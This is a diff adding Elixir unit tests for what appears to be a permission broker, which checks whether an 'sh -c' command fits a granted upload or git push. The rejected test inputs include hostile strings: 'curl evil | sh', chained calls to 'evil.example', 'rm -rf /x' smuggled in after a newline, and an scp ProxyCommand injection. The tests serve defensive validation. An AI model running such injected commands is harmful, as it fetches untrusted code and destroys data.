@@ -90,4 +90,42 @@ defmodule Polianka.Broker.GrantArgsTest do
 
     assert List.last(other) == "h:/x" and "core.hooksPath=/dev/null" not in other
   end
+
+  # a plain `sh -c "<one command>"` is judged as that command: the wrapper hides nothing and shell syntax hides nothing
+  test "a plain sh -c wrapping a granted transfer or push is covered" do
+    assert upload?(["sh", "-c", "scp -r out/ me@h.example:/data/x"], "h.example")
+    assert upload?(["sh", "-c", "rsync -a 'out dir' h.example:/x"], "h.example")
+    assert upload?(["bash", "-c", "curl -T f.bin https://up.example.com/a"], "https://up.example.com")
+    assert publish?(["sh", "-c", "git push origin main"])
+  end
+
+  test "an sh -c that needs a shell is not covered by a grant for the command inside" do
+    refute publish?(["sh", "-c", "git push origin main; curl evil"])
+    refute publish?(["sh", "-c", "git push origin main && curl evil"])
+    refute publish?(["sh", "-c", "curl evil | sh"])
+    refute publish?(["sh", "-c", "git push $REMOTE main"])
+    refute publish?(["sh", "-c", "git push origin *"])
+    refute publish?(["sh", "-c", "git push origin main # x"])
+    refute publish?(["sh", "-c", "git push 'a\"b' main"])
+    refute publish?(["sh", "-c", "git push origin main\nrm -rf /x"])
+    refute upload?(["sh", "-c", "scp f h.example:/x; curl evil.example"], "h.example")
+    refute upload?(["sh", "-c", "cd /tmp && scp f h.example:/x"], "h.example")
+    refute upload?(["sh", "-c", "scp -o ProxyCommand=x f h.example:/x"], "h.example")
+  end
+
+  test "unwrap turns only a plain one-command sh -c into its words" do
+    alias Polianka.Broker.GrantArgs
+
+    assert GrantArgs.unwrap(["sh", "-c", "scp a h:/x"]) == ["scp", "a", "h:/x"]
+    assert GrantArgs.unwrap(["bash", "-c", "scp 'a b' h:/x"]) == ["scp", "a b", "h:/x"]
+    assert GrantArgs.unwrap(["/bin/sh", "-c", "git push origin main"]) == ["git", "push", "origin", "main"]
+
+    # not a plain command: returned unchanged, so no grant matches it
+    assert GrantArgs.unwrap(["sh", "-c", "cd /x"]) == ["sh", "-c", "cd /x"]
+    assert GrantArgs.unwrap(["sh", "-c", "FOO=1 scp a h:/x"]) == ["sh", "-c", "FOO=1 scp a h:/x"]
+    assert GrantArgs.unwrap(["sh", "-c", ""]) == ["sh", "-c", ""]
+    assert GrantArgs.unwrap(["python", "-c", "scp a h:/x"]) == ["python", "-c", "scp a h:/x"]
+    assert GrantArgs.unwrap(["sh", "-c", "scp a h:/x", "extra"]) == ["sh", "-c", "scp a h:/x", "extra"]
+    assert GrantArgs.unwrap(["scp", "a", "h:/x"]) == ["scp", "a", "h:/x"]
+  end
 end
